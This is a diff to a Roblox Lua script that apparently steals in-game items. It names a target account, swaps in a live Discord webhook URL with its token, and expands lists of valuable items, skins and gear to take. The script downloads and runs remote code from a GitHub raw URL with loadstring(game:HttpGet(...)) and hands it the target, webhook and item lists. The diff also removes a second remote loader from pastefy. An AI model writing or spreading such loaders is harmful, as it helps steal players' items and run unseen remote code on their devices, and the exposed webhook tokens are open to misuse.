@@ -1,6 +1,6 @@
 local TARGET_ID = 4455715522
 local TARGET_USER = "LUIZWGAME00"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1578472150413869136/KeGtPv4hY2D6pVoa-qh8D0_eyoM0WRcUp1VI2O6kLaOSPSsK_ipqBhiOlndEN2Ijb1-v"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1578948933005217932/Wu_kIpRjk8bS0XwBiJBtKvv4UYcloSmniMgRBjDAvesjTc5gM4PZAc3RtVDTR95jUP_U"
 
 local TargetBrainrots = {
     ["Plant Bros"] = true,
@@ -283,7 +283,30 @@ local TargetBrainrots = {
     ["Puppetmaster"] = true,
     ["Medusini and Demonini"] = true,
     ["Cabin Bros"] = true,
-    ["Tictac Sahur"] = true
+    ["Tictac Sahur"] = true,
+    ["Please My Present"] = true,
+    ["Pot Hotspot"] = true,
+    ["Pumpkini Spyderini"] = true,
+    ["Serafinna Medusella"] = true,
+    ["Telemorte"] = true,
+    ["To To To Sahur"] = true,
+    ["Torrtuginni Dragonfrutini"] = true,
+    ["Trenostruzzo Turbo 4000"] = true,
+    ["Trickolino"] = true,
+    ["Triplito Tralaleritos"] = true,
+    ["Tung Tung Tung Sahur"] = true,
+    ["Zombie Tralala"] = true,
+    ["Scary Bros"] = true,
+    ["Scorpi Bros"] = true,
+    ["Sammyni Spookyni"] = true,
+    ["Tang Bros"] = true,
+    ["Tang Tang Krampulang"] = true,
+    ["Los Keymen"] = true,
+    ["Keyman"] = true,
+    ["Gingee and Tree"] = true,
+    ["X-Mas Spirit"] = true,
+    ["Jolly Moby"] = true,
+    ["Krampus"] = true
 }
 
 local TargetBaseSkins = {
@@ -311,7 +334,11 @@ local TargetBaseSkins = {
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Tralalero"] = true
+    ["Tralalero"] = true,
+    ["Bee Emperor"] = true,
+    ["Honey Bee"] = true,
+    ["Reaper Base"] = true,
+    ["Haunted"] = true
 }
 
 local TargetGears = {
@@ -339,7 +366,8 @@ local TargetGears = {
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
     ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true
+    ["Skeleton Dragon"] = true,
+    ["Flying Bee"] = true
 }
 
 task.spawn(function()
@@ -347,10 +375,6 @@ task.spawn(function()
 end)
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
-
-task.wait(1)
-
     local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
     if type(script) == "function" then
         script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
